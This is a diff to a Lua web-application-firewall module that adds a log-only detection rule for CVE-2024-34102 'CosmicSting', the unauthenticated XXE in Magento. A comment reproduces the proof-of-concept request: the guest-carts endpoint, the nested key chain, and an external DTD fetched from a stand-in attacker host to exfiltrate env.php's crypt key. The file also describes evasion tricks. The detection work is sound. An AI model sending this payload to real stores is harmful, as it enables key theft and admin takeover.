@@ -6064,7 +6064,8 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
   -- token followed (after blanks) by `:`. Strings are walked whole, so a key
   -- spelled inside a string VALUE is not one. A token cut by the body cap ends
   -- the walk.
-  local function json_keys_hit(body, seen)
+  local function json_keys_hit(body, seen, mark)
+    mark = mark or mmark
     local i, n = 1, #body
     while true do
       local q = body:find('"', i, true)
@@ -6077,7 +6078,7 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
       end
       local after = body:find("[^ \t\r\n]", j + 1)
       if after and body:sub(after, after) == ":"
-         and mmark(seen, util.json_unescape_ascii(body:sub(q + 1, j - 1))) then
+         and mark(seen, util.json_unescape_ascii(body:sub(q + 1, j - 1))) then
         return true
       end
       i = j + 1
@@ -6087,12 +6088,13 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
 
   -- Element names (namespace prefix dropped) and the attribute names inside
   -- each tag of an XML body; text between tags is not read.
-  local function xml_names_hit(body, seen)
+  local function xml_names_hit(body, seen, mark)
+    mark = mark or mmark
     for tag in lower(body):gmatch("<([^<>]*)") do
       local name = tag:match("^%s*/?%s*([%w_%.:%-]+)")
-      if name and mmark(seen, name:match("([^:]*)$")) then return true end
+      if name and mark(seen, name:match("([^:]*)$")) then return true end
       for attr in tag:gmatch("%s([%w_%.:%-]+)%s*=") do
-        if mmark(seen, attr:match("([^:]*)$")) then return true end
+        if mark(seen, attr:match("([^:]*)$")) then return true end
       end
     end
     return false
@@ -6104,12 +6106,13 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
   -- counts, more than PHP registers (it drops text after a `]` that no `[`
   -- follows, and nests 64 levels): a superset, so no spelling PHP reads is
   -- missed.
-  local function form_keys_hit(method, args, body, headers, seen)
+  local function form_keys_hit(method, args, body, headers, seen, mark)
+    mark = mark or mmark
     local hit = false
     each_request_field(method, args, body, headers, function(k)
       if hit then return end
       for key in k:gmatch("%[([^%]]*)%]") do
-        if mmark(seen, key) then hit = true; return end
+        if mark(seen, key) then hit = true; return end
       end
     end)
     return hit
@@ -6346,6 +6349,142 @@ do -- rules 10027 / 10028: locals scoped (the file is near the 200-local cap)
     local c = polyshell_ctx(memo, uri, raw_uri, method, args, body, headers)
     if not c or c.cartsave then return nil end
     if names_scan(memo, c.kind, method, args, c.body, headers, c.media) then return "FILE_INFO_ELSEWHERE" end
+    return nil
+  end
+
+  -- Rule 10038 (logonly burn-in) — CVE-2024-34102 "CosmicSting", Magento
+  -- Open Source / Adobe Commerce 2.3.1 .. 2.4.7 unauthenticated XXE through
+  -- nested deserialization (APSB24-40, fixed 2024-06-11 in 2.4.7-p1 /
+  -- 2.4.6-p6 / 2.4.5-p8 / 2.4.4-p9; 2.3.x is EOL and got nothing). 2.2.x has
+  -- no constructor filling (no getConstructorData) and 2.3.0 passes the
+  -- constructor data raw (no convertValue), so neither builds the nested
+  -- objects (ServiceInputProcessor.php at each tag, read 2026-12-05).
+  -- Sources: the Assetnote write-up (now slcyber.io/research/why-nested-
+  -- deserialization-is-harmful-magento-xxe-cve-2024-34102, read 2026-12-05)
+  -- and spacewasp/public_docs CVE-2024-34102.md (same day). Never from
+  -- memory: the endpoint, the key chain and the mitigation below are theirs.
+  --
+  -- ServiceInputProcessor builds a web API argument's object from the input
+  -- array, and before the fix it also filled CONSTRUCTOR parameters from it
+  -- (matched by exact name), recursively. The PoC: POST /rest/all/V1/guest-
+  -- carts/<any>/estimate-shipping-methods (anonymous) with
+  --   {"address":{"totalsReader":{"collectorList":{"totalCollector":
+  --     {"sourceData":{"data":"<?xml …<!DOCTYPE r [<!ENTITY % sp SYSTEM
+  --       \"http://attacker/dtd.xml\">%sp; …]>…","options":16}}}}}}
+  -- `sourceData` is the constructor parameter that becomes a
+  -- Magento\Framework\Simplexml\Element (a SimpleXMLElement): the XML, with
+  -- the DTD loaded (options 16 = LIBXML_DTDVALID), reads a remote DTD that
+  -- exfiltrates app/etc/env.php (the crypt key, which signs admin JWTs).
+  -- Every XXE-capable constructor parameter in 2.4.7 core is named
+  -- `sourceData` (Sales Config\Ordered, Quote Total\Collector, Sales Total
+  -- Config\Base, App\Config\Base, Simplexml\Config), which is why the
+  -- emergency fix spacewasp quotes blocked that key in the input (its first
+  -- form, on `dataIsURL`, was bypassed). A third-party module can add
+  -- another name: the XML tags are for that. Core GET / DELETE routes take
+  -- no object but SearchCriteria, which reaches no sink, so only writes are
+  -- read. The fleet runs EOL 2.3.x shops (mars, orion), so the edge is their
+  -- only fix.
+  --
+  -- Tags, on a web API call (REST by a write method, SOAP by any), as Magento
+  -- reads the names (every `_` dropped, case ignored — a superset of the
+  -- exact match; JSON keys \u-unescaped, XML element / attribute names,
+  -- query / form bracket keys; a multipart body reaches the input as $_POST):
+  --   SOURCE_DATA   a `sourceData` key anywhere in the input.
+  --   XML_ENTITY    in a REST body (JSON: after json_decode's printable
+  --                 \u-unescape; XML: after &lt; / &#60; / &#x3c;, as the
+  --                 parser hands the text over): an XML entity declaration.
+  --   XML_DTD       the same, an external DTD: a DOCTYPE with SYSTEM, or
+  --                 PUBLIC with a system literal off www.w3.org (an XHTML
+  --                 page saved through the CMS API keeps its W3C doctype; a
+  --                 bare `<!DOCTYPE html>` is neither); or UTF-16 XML in a
+  --                 JSON value (`<\u0000!`, which libxml autodetects and the
+  --                 ASCII scan cannot read).
+  --   OVERSIZE      a REST body cut by the edge (past waf_body_max_len) on
+  --                 the routes a guest or customer reaches (guest-carts,
+  --                 carts/mine): padding in front of `address` would push
+  --                 the key out of view, and Magento ignores unknown keys.
+  -- The XML tags read the whole body, keys too (an entity declaration is no
+  -- key). On a cart-save route 10028 also takes an XML body's entity
+  -- (blocking); this rule logs it as well.
+  -- Logonly first (CLAUDE.md: never straight to block). `is_rest_path` takes
+  -- any /rest/…/v<n>/ path, Magento or not (PostgREST's /rest/v1/ too), so
+  -- the burn-in read must check each hit's host is a Magento shop. A
+  -- promotion to block must add "10038" to cfm.lua's BURNIN_ENFORCE_IDS in
+  -- the same change: unenforced in the burn-in pass, its block would end that
+  -- pass before 10030 / 10028 / 10034 / 10031 / 10033 run there.
+  local function cosmic_mark(seen, name)
+    if (lower(name):gsub("_", "")) == "sourcedata" then seen.sd = true; return true end
+    return false
+  end
+
+  -- XML_ENTITY / XML_DTD in lowered, decoded text, or nil. The DOCTYPE's
+  -- SYSTEM / PUBLIC is matched anchored where the root name starts, with no
+  -- length cap: XML allows any whitespace there.
+  local function cosmic_xml_tag(t)
+    if t:find("<!entity", 1, true) then return "XML_ENTITY" end
+    local i = 1
+    while true do
+      local _, b = t:find("<!doctype", i, true)
+      if not b then break end
+      if t:find("^%s*[^%s%[>]+%s+system[%s\"']", b + 1) then return "XML_DTD" end
+      local _, _, sys = t:find("^%s*[^%s%[>]+%s+public%s*[\"'][^\"']*[\"']%s*[\"']([^\"']*)", b + 1)
+      if sys and not sys:find("^https?://www%.w3%.org/") then return "XML_DTD" end
+      i = b + 1
+    end
+    return nil
+  end
+
+  -- An ASCII character reference as the XML parser decodes it.
+  local function xml_charref(n)
+    n = tonumber(n)
+    return (n and n > 0 and n < 128) and string.char(n) or nil
+  end
+
+  function _M.detect_cve_magento_cosmicsting(uri, raw_uri, method, args, body, headers, body_unread, memo)
+    if body_unread then return nil end
+    local c = polyshell_ctx(memo, uri, raw_uri, method, args, body, headers)
+    if not c then return nil end
+    local seen = {}
+    if ((c.kind == "soap" or has(c.media, "xml")) and xml_names_hit(c.body, seen, cosmic_mark))
+       or (has(c.media, "json") and json_keys_hit(c.body, seen, cosmic_mark))
+       or form_keys_hit(c.write and method or "get", args, c.body, headers, seen, cosmic_mark) then
+      return "SOURCE_DATA"
+    end
+    if c.kind ~= "rest" or c.body == "" then return nil end
+    local b = c.body
+    if has(c.media, "json") then
+      -- Only a body that can hold `<` (raw, \u003c-escaped, or wide) is
+      -- copied; `!` itself may be escaped (`<\u0021`).
+      if b:find("<", 1, true) or b:find("\\u003[cC]") or b:find("\\u0000", 1, true) then
+        -- As the XML parser receives the value: `\"` is its quote, and the
+        -- whitespace escapes json_unescape_ascii keeps as written are blanks.
+        local t = lower(util.json_unescape_ascii(b)):gsub('\\"', '"')
+          :gsub("\\[nrt]", " "):gsub("\\u000[9ad]", " ")
+        local tag = cosmic_xml_tag(t)
+        if tag then return tag end
+        -- UTF-16 / UTF-32 XML in a value (libxml autodetects either): with
+        -- its NULs dropped, a `<!` the ASCII scan could not see.
+        local nonul = t:gsub("\\u0000", "")
+        if nonul ~= t and nonul:find("<!", 1, true) then return "XML_DTD" end
+      end
+    elseif has(c.media, "xml") then
+      if b:find("<!", 1, true) or b:find("&", 1, true) then
+        -- Every ASCII character reference and the predefined entities, as
+        -- the parser decodes them before Magento reads the text (&amp; last).
+        local t = lower(b):gsub("&#x(%x+);", function(h) return xml_charref(tonumber(h, 16)) end)
+          :gsub("&#(%d+);", xml_charref):gsub("&lt;", "<"):gsub("&gt;", ">"):gsub("&quot;", '"')
+          :gsub("&apos;", "'"):gsub("&amp;", "&")
+        local tag = cosmic_xml_tag(t)
+        if tag then return tag end
+      end
+    end
+    if c.write and #b > 0 and body_was_cut(b, headers) then
+      local p = lower((raw_uri and raw_uri:match("^[^?#]*")) or uri or "")
+      local q = lower(uri or "")
+      if p:find("/guest%-carts/") or p:find("/carts/mine") or q:find("/guest%-carts/") or q:find("/carts/mine") then
+        return "OVERSIZE"
+      end
+    end
     return nil
   end
 end
